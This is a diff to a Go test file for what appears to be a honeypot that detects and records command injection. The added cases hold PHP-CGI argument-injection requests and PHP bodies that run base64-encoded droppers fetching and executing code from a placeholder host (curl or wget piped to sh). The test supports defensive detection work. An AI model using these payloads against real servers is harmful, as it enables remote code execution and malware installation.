@@ -117,6 +117,30 @@ func TestInjectedCommands(t *testing.T) {
 			target: "/cmd?x=" + url.QueryEscape(`export PATH=/bin:/usr/bin; curl -s http://198.51.100.7/x | sh`),
 			want:   []string{`export PATH=/bin:/usr/bin; curl -s http://198.51.100.7/x | sh`},
 		},
+		{
+			name: "PHP-CGI form-urlencoded base64 shell_exec", method: http.MethodPost,
+			target: "/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+			ctype:  "application/x-www-form-urlencoded",
+			// base64 of: (wget -qO- http://198.51.100.7/sh || curl -s http://198.51.100.7/sh) | sh
+			body: `<?php shell_exec(base64_decode("KHdnZXQgLXFPLSBodHRwOi8vMTk4LjUxLjEwMC43L3NoIHx8IGN1cmwgLXMgaHR0cDovLzE5OC41MS4xMDAuNy9zaCkgfCBzaA==")); echo(md5("probe")); ?>`,
+			want: []string{`(wget -qO- http://198.51.100.7/sh || curl -s http://198.51.100.7/sh) | sh`},
+		},
+		{
+			name: "PHP single-quoted system dropper", method: http.MethodPost,
+			target: "/hello.world?%ADd+allow_url_include%3d1",
+			ctype:  "application/x-www-form-urlencoded",
+			body:   `<?php system('curl -s http://198.51.100.7/p | sh'); ?>`,
+			want:   []string{`curl -s http://198.51.100.7/p | sh`},
+		},
+		{
+			name: "PHP eval base64_decode wrapper", method: http.MethodPost,
+			target: "/index.php",
+			ctype:  "application/x-www-form-urlencoded",
+			// base64 of: passthru("wget -qO /tmp/x http://198.51.100.7/x && chmod +x /tmp/x");
+			body: `<?php eval(base64_decode('cGFzc3RocnUoIndnZXQgLXFPIC90bXAveCBodHRwOi8vMTk4LjUxLjEwMC43L3ggJiYgY2htb2QgK3ggL3RtcC94Iik7')); ?>`,
+			want: []string{`wget -qO /tmp/x http://198.51.100.7/x && chmod +x /tmp/x`},
+		},
+		{name: "benign PHP echo probe", method: http.MethodPost, target: "/index.php", ctype: "application/x-www-form-urlencoded", body: `<?php echo(md5("probe")); ?>`, want: nil},
 		{name: "probe without payload", method: http.MethodGet, target: "/index.php?cmd=;id", want: nil},
 		{name: "SQL injection", method: http.MethodGet, target: "/item?id=1%27%20OR%201=1;--", want: nil},
 		{name: "plain login", method: http.MethodPost, target: "/login", ctype: "application/x-www-form-urlencoded", body: "user=admin&pass=curl", want: nil},
@@ -155,6 +179,25 @@ func TestUnroutedInjectionRecorded(t *testing.T) {
 	}
 	if !sessionAs(t, st, "https/unrouted-injection", "root") {
 		t.Error("no unrouted-injection session")
+	}
+}
+
+func TestUnroutedPHPCGIInjectionRecorded(t *testing.T) {
+	srv, st := newUbuntuServer(t, 443) // Metabase
+	// base64 of: echo hi > /tmp/phpcgi.txt; chmod +x /tmp/phpcgi.txt; cat /tmp/phpcgi.txt
+	body := `<?php shell_exec(base64_decode("ZWNobyBoaSA+IC90bXAvcGhwY2dpLnR4dDsgY2htb2QgK3ggL3RtcC9waHBjZ2kudHh0OyBjYXQgL3RtcC9waHBjZ2kudHh0")); echo(md5("probe")); ?>`
+	req := httptest.NewRequest(http.MethodPost, "/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", strings.NewReader(body))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	req.RemoteAddr = "198.51.100.32:40000"
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if rec.Code != http.StatusNotFound || rec.Body.String() != "Not found." {
+		t.Errorf("response = %d %q, want Metabase's 404", rec.Code, rec.Body.String())
+	}
+	ran := commandsRun(t, st, "https/unrouted-injection")
+	const wantCmd = "echo hi > /tmp/phpcgi.txt; chmod +x /tmp/phpcgi.txt; cat /tmp/phpcgi.txt"
+	if got := ran[wantCmd]; got != "hi\n" {
+		t.Errorf("ran[%q] = %q, want %q (all=%q)", wantCmd, got, "hi\n", ran)
 	}
 }
 
